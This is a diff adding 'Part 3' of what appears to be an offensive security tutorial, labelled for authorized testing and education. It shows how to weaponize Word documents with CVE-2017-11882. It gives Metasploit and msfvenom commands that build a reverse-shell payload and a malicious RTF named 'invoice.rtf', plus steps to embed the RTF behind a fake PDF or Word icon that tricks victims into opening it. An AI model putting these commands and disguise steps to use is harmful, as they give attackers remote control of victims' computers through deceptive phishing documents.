@@ -461,3 +461,113 @@ If a listener is waiting, the reverse shell session is established.
 - The macro reconstructs the original PowerShell command before executing it.
 - Execution requires **user interaction**, specifically enabling macros within Microsoft Word.
 - Modern AV and EDR products analyze both VBA behavior and PowerShell execution, making this technique detectable despite payload splitting.
+
+# Part 3 — Building the Payload & Hiding It in Word (CVE-2017-11882)
+
+> **Part 3:** How the RTF payload is built and embedded in a Word file as a fake icon.  
+> *For authorized security testing and educational purposes only.*
+
+---
+
+# 📌 Quick Summary
+
+Use the `office_ms17_11882` module in **Metasploit** to create an **RTF** file containing a payload. Then embed this RTF inside a Microsoft Word document as an **OLE (Object Linking and Embedding)** object and display it as a normal-looking icon. When the victim clicks the icon, the exploit is triggered and a **Meterpreter** session connects back.
+
+> **We use the payload generated in Part 1:**
+>
+> ```bash
+> msfvenom -p windows/shell_reverse_tcp \
+> LHOST=<attacker-ip> \
+> LPORT=<attacker-listener-port> \
+> -f hta-psh \
+> -o /var/www/html/file.hta
+> ```
+
+---
+
+# 1. Generate the Malicious RTF
+
+```bash
+msfconsole
+
+use exploit/windows/fileformat/office_ms17_11882
+
+set PAYLOAD windows/meterpreter/reverse_tcp
+set LHOST <your-ip>
+set LPORT <your-port>
+set FILENAME invoice.rtf
+
+run
+```
+
+---
+
+## What This Does
+
+- Uses **CVE-2017-11882**, a **buffer overflow** vulnerability in the Microsoft Office **Equation Editor**.
+- Targets vulnerable versions of **Microsoft Office 2007, 2010, 2013, and 2016**.
+- Generates an **RTF** document named `invoice.rtf`.
+- The generated RTF contains a **malicious OLE object** that triggers the vulnerability when opened on a vulnerable Office installation.
+
+---
+
+# 2. Embed It in Word and Hide It as an Icon
+
+## Steps
+
+1. Open a new **Microsoft Word** document.
+2. Go to **Insert → Object**.
+3. Select the **Create from File** tab.
+4. Browse and choose `invoice.rtf`.
+5. **Enable** **Display as icon**.
+6. Click **OK**.
+7. Right-click the icon and select **Change Icon**.
+8. Replace it with a familiar-looking icon (such as a **PDF**, **Word**, or **Image** icon).
+
+---
+
+## Why Do This?
+
+The victim sees what appears to be a normal embedded document.
+
+However, when the icon is opened, Microsoft Word loads the embedded **RTF** object. On vulnerable systems, the **Equation Editor** processes the object, the vulnerability is triggered, and the payload executes.
+
+---
+
+# 🧠 What Happens in the End
+
+```text
+Victim Opens Word Document
+            │
+            ▼
+Clicks Embedded Icon
+            │
+            ▼
+Embedded RTF Opens
+            │
+            ▼
+Office Loads Equation Editor
+            │
+            ▼
+CVE-2017-11882 Buffer Overflow
+            │
+            ▼
+Payload Executes
+            │
+            ▼
+Reverse Meterpreter Session
+            │
+            ▼
+Attacker Gains Control
+```
+
+---
+
+# 📌 Difference from Part 2 (VBA Macro)
+
+| Part 2 (VBA Macro) | Part 3 (CVE-2017-11882) |
+|--------------------|-------------------------|
+| Requires Office macros | Does **not** require macros |
+| Depends on the user enabling macros | Exploits a software vulnerability |
+| Uses VBA code | Uses the Equation Editor vulnerability |
+| User usually sees a macro warning | The user may not notice anything unusual |
